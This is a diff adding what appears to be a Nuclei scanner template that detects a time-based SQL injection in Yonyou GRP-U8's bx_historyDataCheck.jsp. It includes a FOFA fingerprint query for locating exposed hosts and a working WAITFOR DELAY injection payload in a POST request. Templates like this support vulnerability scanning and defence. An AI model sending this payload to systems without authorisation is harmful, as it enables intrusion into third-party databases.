@@ -1,0 +1,50 @@
+id: yonyou-u8-sqli
+
+info:
+  name: Yonyou U8 bx_historyDataCheck - SQL Injection
+  author: xianke
+  severity: high
+  description: |
+    Yonyou U8 Grp contains a SQL injection vulnerability.
+  reference:
+    - https://github.com/zan8in/afrog/blob/main/v2/pocs/afrog-pocs/vulnerability/yonyou-grp-u8-bx_historyDataChecks-sqli.yaml
+    - https://github.com/MD-SEC/MDPOCS/blob/main/Yongyou_Grp_U8_bx_historyDataCheck_Sql_Poc.py
+  classification:
+    cwe-id: CWE-89
+  metadata:
+    verified: true
+    max-request: 2
+    fofa-query: icon_hash="-299520369"
+  tags: time-based-sqli,yonyou,grp,sqli,vuln
+
+flow: http(1) && http(2)
+
+
+http:
+  - raw:
+      - |
+        GET /login.jsp HTTP/1.1
+        Host: {{Hostname}}
+
+    matchers:
+      - type: word
+        words:
+          - 'GRP-U8'
+        internal: true
+
+  - raw:
+      - |
+        @timeout: 20s
+        POST /u8qx/bx_historyDataCheck.jsp HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        userName='%3bWAITFOR+DELAY+'0%3a0%3a6'--%26ysnd%3d%26historyFlag%3d
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'duration>=6'
+          - 'contains(content_type, "text/html")'
+        condition: and
+# digest: 4a0a00473045022008e71dc1a504362ed9a83c4eba6398e7ba1e64db72033588334928ed7ce3944c022100a405f22daf49149b0364c2a9335afc3728e1520a564ca06a970718d7a0432629:922c64590222798bb761d5b6d8e72950
